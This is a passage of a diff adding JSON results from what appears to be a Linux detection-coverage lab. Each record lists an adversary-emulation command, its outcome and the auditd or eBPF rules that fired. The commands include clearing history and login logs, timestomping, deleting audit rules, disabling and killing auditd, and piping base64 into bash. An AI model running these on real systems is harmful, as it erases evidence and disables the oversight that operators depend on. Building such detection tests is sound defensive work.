+          "rule_id": "0200581b-ec40-5219-80f1-bfc61c53de03",
+          "title": "Bash History Cleared in Memory (eBPF)",
+          "level": "medium",
+          "techniques": [
+            "T1070.003"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640494.842915\", \"Session\": \"487\", \"Kind\": \"bash_clear_history\", \"ProcessId\": \"5726\", \"ParentProcessId\": \"5159\", \"Uid\": \"0\", \"Comm\": \"bash\", \"Detail\": \"history -c\"}",
+          "sensor": "ebpf",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1685.006-overwrite-wtmp",
+      "technique": "T1685.006",
+      "technique_name": "Disable or Modify Tools: Clear Linux or Mac System Logs",
+      "tactic": "defense-impairment",
+      "source": "art",
+      "guid": "d304b2dc-90b4-4465-a650-16ddd503f7b5",
+      "test_name": "Overwrite Linux Log",
+      "variant": false,
+      "command": "echo 0> /var/log/wtmp\n",
+      "session": "488",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "bd80f3fe-6dee-5cfb-9bcf-70b25fc8aced",
+          "title": "Login Records Modified Outside the Login Stack",
+          "level": "high",
+          "techniques": [
+            "T1685.006"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640495.866\", \"Session\": \"488\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5727\", \"Image\": \"/usr/bin/bash\", \"Comm\": \"bash\", \"Key\": \"login_logs\", \"Syscall\": \"openat\", \"Operation\": \"truncate\", \"TargetFilename\": \"/var/log/wtmp\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1685.006-truncate-btmp-lastlog",
+      "technique": "T1685.006",
+      "technique_name": "Disable or Modify Tools: Clear Linux or Mac System Logs",
+      "tactic": "defense-impairment",
+      "source": "custom",
+      "guid": "",
+      "test_name": "truncate btmp and lastlog",
+      "variant": true,
+      "command": "truncate -s 0 /var/log/lastlog\ncat /dev/null > /var/log/btmp\n",
+      "session": "489",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "bd80f3fe-6dee-5cfb-9bcf-70b25fc8aced",
+          "title": "Login Records Modified Outside the Login Stack",
+          "level": "high",
+          "techniques": [
+            "T1685.006"
+          ],
+          "kind": "detection",
+          "events": 2,
+          "sample": "{\"EventTime\": \"1797640497.534\", \"Session\": \"489\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5742\", \"Image\": \"/usr/bin/truncate\", \"Comm\": \"truncate\", \"Key\": \"login_logs\", \"Syscall\": \"openat\", \"Operation\": \"write\", \"TargetFilename\": \"/var/log/lastlog\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1070.004-shred",
+      "technique": "T1070.004",
+      "technique_name": "Indicator Removal: File Deletion",
+      "tactic": "stealth",
+      "source": "art",
+      "guid": "039b4b10-2900-404b-b67f-4b6d49aa6499",
+      "test_name": "Overwrite and delete a file with shred",
+      "variant": false,
+      "command": "shred -u /tmp/victim-shred.txt\n",
+      "session": "492",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "880a33a0-7795-5024-9034-267c0c918dcf",
+          "title": "File Securely Deleted with shred",
+          "level": "medium",
+          "techniques": [
+            "T1070.004"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640499.258\", \"Session\": \"492\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5761\", \"ParentProcessId\": \"5760\", \"Image\": \"/usr/bin/shred\", \"OriginalArgv0\": \"shred\", \"CommandLine\": \"shred -u /tmp/victim-shred.txt\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c shred -u /tmp/victim-shred.txt\", \"Comm\": \"shred\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1070.006-touch-t",
+      "technique": "T1070.006",
+      "technique_name": "Indicator Removal: Timestomp",
+      "tactic": "stealth",
+      "source": "art",
+      "guid": "20ef1523-8758-4898-b5a2-d026cc3d2c52",
+      "test_name": "Set a file's modification timestamp",
+      "variant": false,
+      "command": "touch -m -t 197001010000.00 /tmp/T1070.006-modification.txt\n",
+      "session": "495",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "79bc0318-e776-530c-83a1-08afb3983aeb",
+          "title": "File Timestamp Set Explicitly with touch",
+          "level": "medium",
+          "techniques": [
+            "T1070.006"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640500.290\", \"Session\": \"495\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5765\", \"ParentProcessId\": \"5764\", \"Image\": \"/usr/bin/touch\", \"OriginalArgv0\": \"touch\", \"CommandLine\": \"touch -m -t 197001010000.00 /tmp/T1070.006-modification.txt\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c touch -m -t 197001010000.00 /tmp/T1070.006-modification.txt\", \"Comm\": \"touch\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "2144bafd-19c5-5ed4-b357-8823b5f191d9",
+          "title": "File Timestamps Set to Explicit Values",
+          "level": "low",
+          "techniques": [
+            "T1070.006"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640500.290\", \"Session\": \"495\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5765\", \"Image\": \"/usr/bin/touch\", \"Comm\": \"touch\", \"Key\": \"time_mod\", \"Syscall\": \"utimensat\", \"Operation\": \"set_time\", \"ExplicitTimes\": \"true\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1070.006-touch-reference",
+      "technique": "T1070.006",
+      "technique_name": "Indicator Removal: Timestomp",
+      "tactic": "stealth",
+      "source": "art",
+      "guid": "631ea661-d661-44b0-abdb-7a7f3fc08e50",
+      "test_name": "Modify file timestamps using reference file",
+      "variant": false,
+      "command": "touch /tmp/T1070.006-reference.txt\ntouch -acmr /bin/sh /tmp/T1070.006-reference.txt\n",
+      "session": "497",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "79bc0318-e776-530c-83a1-08afb3983aeb",
+          "title": "File Timestamp Set Explicitly with touch",
+          "level": "medium",
+          "techniques": [
+            "T1070.006"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640501.318\", \"Session\": \"497\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5770\", \"ParentProcessId\": \"5768\", \"Image\": \"/usr/bin/touch\", \"OriginalArgv0\": \"touch\", \"CommandLine\": \"touch -acmr /bin/sh /tmp/T1070.006-reference.txt\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c touch /tmp/T1070.006-reference.txt\\ntouch -acmr /bin/sh /tmp/T1070.006-reference.txt\", \"Comm\": \"touch\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "2144bafd-19c5-5ed4-b357-8823b5f191d9",
+          "title": "File Timestamps Set to Explicit Values",
+          "level": "low",
+          "techniques": [
+            "T1070.006"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640501.318\", \"Session\": \"497\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5770\", \"Image\": \"/usr/bin/touch\", \"Comm\": \"touch\", \"Key\": \"time_mod\", \"Syscall\": \"utimensat\", \"Operation\": \"set_time\", \"TargetFilename\": \"/tmp/T1070.006-reference.txt\", \"ExplicitTimes\": \"true\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1140-base64-d",
+      "technique": "T1140",
+      "technique_name": "Deobfuscate/Decode Files or Information",
+      "tactic": "stealth",
+      "source": "art",
+      "guid": "b4f6a567-a27a-41e5-b8ef-ac4b4008bb7e",
+      "test_name": "Base64 decoding with shell utilities",
+      "variant": false,
+      "command": "ENCODED=$(echo 'Hello from Atomic Red Team test T1140!' | base64)\nprintf $ENCODED | base64 -d\necho $ENCODED | base64 -d\necho $(echo $ENCODED) | base64 -d\necho $ENCODED > /tmp/T1140.encoded && base64 -d /tmp/T1140.encoded\necho $ENCODED > /tmp/T1140.encoded && base64 -d < /tmp/T1140.encoded\necho $ENCODED > /tmp/T1140.encoded && cat /tmp/T1140.encoded | base64 -d\necho $ENCODED > /tmp/T1140.encoded && cat < /tmp/T1140.encoded | base64 -d\nbash -c \"{echo,\\\"$(echo $ENCODED)\\\"}|{base64,-d}\"\n",
+      "session": "499",
+      "exit": 0,
+      "outcome": "hunting",
+      "detected_by": [],
+      "rules_fired": [
+        {
+          "rule_id": "5c0bc1c2-c545-5543-a5c4-e6cbbbe752f9",
+          "title": "Base64 Decoding on the Command Line",
+          "level": "low",
+          "techniques": [
+            "T1140"
+          ],
+          "kind": "detection",
+          "events": 8,
+          "sample": "{\"EventTime\": \"1797640502.346\", \"Session\": \"499\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5778\", \"ParentProcessId\": \"5773\", \"Image\": \"/usr/bin/base64\", \"OriginalArgv0\": \"base64\", \"CommandLine\": \"base64 -d\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c ENCODED=$(echo 'Hello from Atomic Red Team test T1140!' | base64)\\nprintf $ENCODED | base64 -d\\necho $ENCODED | base64 -d\\necho $(echo $ENCODED) | base64 -d\\necho $ENCODED > /tmp/T1140.encoded && base64 -d /tmp/T1140.encoded\\necho $ENCODED > /tmp/T1140.encoded && base64 -d < /tmp/T1140.encoded",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1036.005-dot-dot-dot-dir",
+      "technique": "T1036.005",
+      "technique_name": "Masquerading: Match Legitimate Resource Name or Location",
+      "tactic": "stealth",
+      "source": "art",
+      "guid": "812c3ab8-94b0-4698-a9bf-9420af23ce24",
+      "test_name": "Execute a process from a directory masquerading as the current parent directory",
+      "variant": false,
+      "command": "mkdir $HOME/...\ncp $(which sh) $HOME/...\n$HOME/.../sh -c \"echo Hello from the Atomic Red Team test T1036.005#1\"\n",
+      "session": "500",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "47c59287-0ee6-57fd-bae9-0f660f3d552a",
+          "title": "Execution from a Deceptively Named Directory",
+          "level": "high",
+          "techniques": [
+            "T1036.005",
+            "T1564.001"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640503.378\", \"Session\": \"500\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5798\", \"ParentProcessId\": \"5794\", \"Image\": \"/root/.../sh\", \"OriginalArgv0\": \"/root/.../sh\", \"CommandLine\": \"/root/.../sh -c echo Hello from the Atomic Red Team test T1036.005#1\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c mkdir $HOME/...\\ncp $(which sh) $HOME/...\\n$HOME/.../sh -c \\\"echo Hello from the Atomic Red Team test T1036.005#1\\\"\", \"Comm\": \"sh\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1036.003-fake-crond",
+      "technique": "T1036.003",
+      "technique_name": "Masquerading: Rename Legitimate Utilities",
+      "tactic": "stealth",
+      "source": "art",
+      "guid": "a315bfff-7a98-403b-b442-2ea1b255e556",
+      "test_name": "Masquerading as FreeBSD or Linux crond process.",
+      "variant": false,
+      "command": "cp /bin/sh /tmp/crond;\necho 'sleep 5' | /tmp/crond\n",
+      "session": "502",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "12c23137-2366-5601-a4a8-e359653a14d5",
+          "title": "System Process Name Running from a Temp Directory",
+          "level": "high",
+          "techniques": [
+            "T1036.003",
+            "T1036.004"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640504.402\", \"Session\": \"502\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5805\", \"ParentProcessId\": \"5802\", \"Image\": \"/tmp/crond\", \"OriginalArgv0\": \"/tmp/crond\", \"CommandLine\": \"/tmp/crond\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c cp /bin/sh /tmp/crond;\\necho 'sleep 5' | /tmp/crond\", \"Comm\": \"crond\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "347fc7e2-adf8-5340-acfa-ac9bc9b2b12b",
+          "title": "Program Executed from a World-Writable Directory",
+          "level": "medium",
+          "techniques": [
+            "T1059.004"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640504.402\", \"Session\": \"502\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5805\", \"ParentProcessId\": \"5802\", \"Image\": \"/tmp/crond\", \"OriginalArgv0\": \"/tmp/crond\", \"CommandLine\": \"/tmp/crond\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c cp /bin/sh /tmp/crond;\\necho 'sleep 5' | /tmp/crond\", \"Comm\": \"crond\"}",
+          "sensor": "auditd",
+          "maps_to_test": false
+        }
+      ]
+    },
+    {
+      "id": "T1564.001-hidden-dir",
+      "technique": "T1564.001",
+      "technique_name": "Hide Artifacts: Hidden Files and Directories",
+      "tactic": "stealth",
+      "source": "art",
+      "guid": "61a782e5-9a19-40b5-8ba4-69a4b9f3d7be",
+      "test_name": "Create a hidden file in a hidden directory",
+      "variant": false,
+      "command": "mkdir /var/tmp/.hidden-directory\necho \"T1564.001\" > /var/tmp/.hidden-directory/.hidden-file\n",
+      "session": "504",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "4ce23d32-3175-59d1-8664-e04ffc93b99b",
+          "title": "Hidden Directory Created in a Temp Location",
+          "level": "medium",
+          "techniques": [
+            "T1564.001"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640510.426\", \"Session\": \"504\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5810\", \"ParentProcessId\": \"5809\", \"Image\": \"/usr/bin/mkdir\", \"OriginalArgv0\": \"mkdir\", \"CommandLine\": \"mkdir /var/tmp/.hidden-directory\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c mkdir /var/tmp/.hidden-directory\\necho \\\"T1564.001\\\" > /var/tmp/.hidden-directory/.hidden-file\", \"Comm\": \"mkdir\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1685.004-delete-all-rules",
+      "technique": "T1685.004",
+      "technique_name": "Disable or Modify Tools: Disable or Modify Linux Audit System Log",
+      "tactic": "defense-impairment",
+      "source": "art",
+      "guid": "33a29ab1-cabb-407f-9448-269041bf2856",
+      "test_name": "Delete all auditd rules using auditctl",
+      "variant": false,
+      "command": "auditctl -D\n",
+      "session": "507",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "b0eb7c00-3454-5312-b08a-f3323e625ded",
+          "title": "Audit Rules Removed",
+          "level": "high",
+          "techniques": [
+            "T1685.004"
+          ],
+          "kind": "detection",
+          "events": 45,
+          "sample": "{\"EventTime\": \"1797640511.450\", \"Session\": \"507\", \"type\": \"CONFIG_CHANGE\", \"key\": \"(null)\", \"SYSCALL\": \"sendto\", \"success\": \"yes\", \"exe\": \"/usr/sbin/auditctl\", \"comm\": \"auditctl\", \"uid\": \"0\", \"auid\": \"0\", \"pid\": \"5816\", \"ppid\": \"5815\", \"cwd\": \"/tmp/lab-work\", \"op\": \"remove_rule\", \"res\": \"1\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "0582c763-d917-51aa-87aa-cc8b07741379",
+          "title": "auditctl Used to Delete Rules or Disable Auditing",
+          "level": "high",
+          "techniques": [
+            "T1685.004"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640511.450\", \"Session\": \"507\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5816\", \"ParentProcessId\": \"5815\", \"Image\": \"/usr/sbin/auditctl\", \"OriginalArgv0\": \"auditctl\", \"CommandLine\": \"auditctl -D\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c auditctl -D\", \"Comm\": \"auditctl\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1685.004-disable-auditing",
+      "technique": "T1685.004",
+      "technique_name": "Disable or Modify Tools: Disable or Modify Linux Audit System Log",
+      "tactic": "defense-impairment",
+      "source": "art",
+      "guid": "7906f0a6-b527-46ee-9026-6e81a9184e08",
+      "test_name": "Disable auditd using auditctl",
+      "variant": false,
+      "command": "auditctl -e 0\n",
+      "session": "510",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "211be893-a08e-51f1-bcdf-bb4874d5d95e",
+          "title": "Kernel Auditing Disabled",
+          "level": "critical",
+          "techniques": [
+            "T1685.004"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640513.918\", \"Session\": \"510\", \"type\": \"CONFIG_CHANGE\", \"key\": \"(null)\", \"SYSCALL\": \"sendto\", \"success\": \"yes\", \"exe\": \"/usr/sbin/auditctl\", \"comm\": \"auditctl\", \"uid\": \"0\", \"auid\": \"0\", \"pid\": \"5844\", \"ppid\": \"5843\", \"op\": \"set\", \"res\": \"1\", \"audit_enabled\": \"0\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "0582c763-d917-51aa-87aa-cc8b07741379",
+          "title": "auditctl Used to Delete Rules or Disable Auditing",
+          "level": "high",
+          "techniques": [
+            "T1685.004"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640513.918\", \"Session\": \"510\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5844\", \"ParentProcessId\": \"5843\", \"Image\": \"/usr/sbin/auditctl\", \"OriginalArgv0\": \"auditctl\", \"CommandLine\": \"auditctl -e 0\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c auditctl -e 0\", \"Comm\": \"auditctl\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1685.004-remove-one-watch",
+      "technique": "T1685.004",
+      "technique_name": "Disable or Modify Tools: Disable or Modify Linux Audit System Log",
+      "tactic": "defense-impairment",
+      "source": "custom",
+      "guid": "",
+      "test_name": "remove one audit watch",
+      "variant": true,
+      "command": "auditctl -W /etc/shadow -p rwa -k shadow\n",
+      "session": "512",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "b0eb7c00-3454-5312-b08a-f3323e625ded",
+          "title": "Audit Rules Removed",
+          "level": "high",
+          "techniques": [
+            "T1685.004"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640515.658\", \"Session\": \"512\", \"type\": \"CONFIG_CHANGE\", \"key\": \"(null)\", \"SYSCALL\": \"sendto\", \"success\": \"yes\", \"exe\": \"/usr/sbin/auditctl\", \"comm\": \"auditctl\", \"uid\": \"0\", \"auid\": \"0\", \"pid\": \"5863\", \"ppid\": \"5862\", \"op\": \"remove_rule\", \"res\": \"1\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "0582c763-d917-51aa-87aa-cc8b07741379",
+          "title": "auditctl Used to Delete Rules or Disable Auditing",
+          "level": "high",
+          "techniques": [
+            "T1685.004"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640515.654\", \"Session\": \"512\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5863\", \"ParentProcessId\": \"5862\", \"Image\": \"/usr/sbin/auditctl\", \"OriginalArgv0\": \"auditctl\", \"CommandLine\": \"auditctl -W /etc/shadow -p rwa -k shadow\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c auditctl -W /etc/shadow -p rwa -k shadow\", \"Comm\": \"auditctl\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1685-kill-auditd",
+      "technique": "T1685",
+      "technique_name": "Disable or Modify Tools",
+      "tactic": "defense-impairment",
+      "source": "custom",
+      "guid": "",
+      "test_name": "kill auditd",
+      "variant": false,
+      "command": "pkill -x auditd\n",
+      "session": "514",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "9b09f485-b1ac-5f13-8fb4-edc61cc9d409",
+          "title": "Audit Daemon Stopped",
+          "level": "critical",
+          "techniques": [
+            "T1685"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640518.076\", \"Session\": \"514\", \"type\": \"DAEMON_END\", \"uid\": \"0\", \"auid\": \"0\", \"pid\": \"5888\", \"op\": \"terminate\", \"res\": \"success\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "57bd4191-40de-59d8-a89e-b1d50940971c",
+          "title": "Security or Logging Agent Killed",
+          "level": "high",
+          "techniques": [
+            "T1685"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640518.066\", \"Session\": \"514\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5888\", \"ParentProcessId\": \"5887\", \"Image\": \"/usr/bin/pgrep\", \"OriginalArgv0\": \"pkill\", \"CommandLine\": \"pkill -x auditd\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c pkill -x auditd\", \"Comm\": \"pkill\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "630ba2ba-859b-5750-8d27-547a3990ecab",
+          "title": "Security Tool Enumeration",
+          "level": "medium",
+          "techniques": [
+            "T1518.001"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640518.066\", \"Session\": \"514\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5888\", \"ParentProcessId\": \"5887\", \"Image\": \"/usr/bin/pgrep\", \"OriginalArgv0\": \"pkill\", \"CommandLine\": \"pkill -x auditd\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c pkill -x auditd\", \"Comm\": \"pkill\"}",
+          "sensor": "auditd",
+          "maps_to_test": false
+        }
+      ]
+    },
+    {
+      "id": "T1222.002-chattr-remove-immutable",
+      "technique": "T1222.002",
+      "technique_name": "File and Directory Permissions Modification: Linux and Mac File and Directory Permissions Modification",
+      "tactic": "defense-impairment",
+      "source": "art",
+      "guid": "e7469fe2-ad41-4382-8965-99b94dd3c13f",
+      "test_name": "chattr - Remove immutable file attribute",
+      "variant": false,
+      "command": "chattr -i /var/tmp/lab-locked.conf\n",
+      "session": "516",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "bffaf5a2-c4a2-5cd3-ad0f-582b90361f62",
+          "title": "Immutable or Append-Only Attribute Changed",
+          "level": "medium",
+          "techniques": [
+            "T1222.002"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640520.698\", \"Session\": \"516\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5923\", \"ParentProcessId\": \"5922\", \"Image\": \"/usr/bin/chattr\", \"OriginalArgv0\": \"chattr\", \"CommandLine\": \"chattr -i /var/tmp/lab-locked.conf\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c chattr -i /var/tmp/lab-locked.conf\", \"Comm\": \"chattr\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1059.004-tmp-script",
+      "technique": "T1059.004",
+      "technique_name": "Command and Scripting Interpreter: Unix Shell",
+      "tactic": "execution",
+      "source": "art",
+      "guid": "8cd1947b-4a54-41fb-b5ea-07d0ace04f81",
+      "test_name": "New script file in the tmp directory",
+      "variant": false,
+      "command": "TMPFILE=$(mktemp)\necho \"id\" > $TMPFILE\nbash $TMPFILE\n",
+      "session": "518",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "347fc7e2-adf8-5340-acfa-ac9bc9b2b12b",
+          "title": "Program Executed from a World-Writable Directory",
+          "level": "medium",
+          "techniques": [
+            "T1059.004"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640521.726\", \"Session\": \"518\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5929\", \"ParentProcessId\": \"5927\", \"Image\": \"/usr/bin/bash\", \"OriginalArgv0\": \"bash\", \"CommandLine\": \"bash /tmp/tmp.rgJsl7tSt2\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c TMPFILE=$(mktemp)\\necho \\\"id\\\" > $TMPFILE\\nbash $TMPFILE\", \"Comm\": \"bash\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1059.004-awk-shell",
+      "technique": "T1059.004",
+      "technique_name": "Command and Scripting Interpreter: Unix Shell",
+      "tactic": "execution",
+      "source": "art",
+      "guid": "ee72b37d-b8f5-46a5-a9e7-0ff50035ffd5",
+      "test_name": "Shell Creation using awk command",
+      "variant": false,
+      "command": "awk 'BEGIN {system(\"/bin/sh &\")}'",
+      "session": "520",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "ea8fa9da-94bf-5835-b75a-bf1bb42f14d3",
+          "title": "Shell Spawned by a Non-Shell Program (GTFOBins Pattern)",
+          "level": "medium",
+          "techniques": [
+            "T1059.004"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640522.762\", \"Session\": \"520\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5935\", \"ParentProcessId\": \"5934\", \"Image\": \"/usr/bin/dash\", \"OriginalArgv0\": \"sh\", \"CommandLine\": \"sh -c -- /bin/sh &\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/mawk\", \"ParentCommandLine\": \"awk BEGIN {system(\\\"/bin/sh &\\\")}\", \"Comm\": \"sh\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1059.004-base64-to-bash",
+      "technique": "T1059.004",
+      "technique_name": "Command and Scripting Interpreter: Unix Shell",
+      "tactic": "execution",
+      "source": "art",
+      "guid": "5bec4cc8-f41e-437b-b417-33ff60acf9af",
+      "test_name": "Obfuscated command line scripts",
+      "variant": false,
+      "command": "[ \"$(uname)\" = 'FreeBSD' ] && encodecmd=\"b64encode -r -\" && decodecmd=\"b64decode -r\" || encodecmd=\"base64 -w 0\" && decodecmd=\"base64 -d\"\nART=$(echo -n \"id\" | $encodecmd)\necho \"\\$ART=$ART\"\necho -n \"$ART\" | $decodecmd |/bin/bash\nunset ART\n",
+      "session": "521",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "ff552054-8132-5741-ac48-265683055275",
+          "title": "Base64 Decoded Straight into a Shell",
+          "level": "high",
+          "techniques": [
+            "T1059.004",
+            "T1140"
+          ],
+          "kind": "correlation",
+          "events": 1,
+          "sample": "temporal=2 over 2 events, group {'Session': '521', 'ParentProcessId': '5937'}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "5c0bc1c2-c545-5543-a5c4-e6cbbbe752f9",
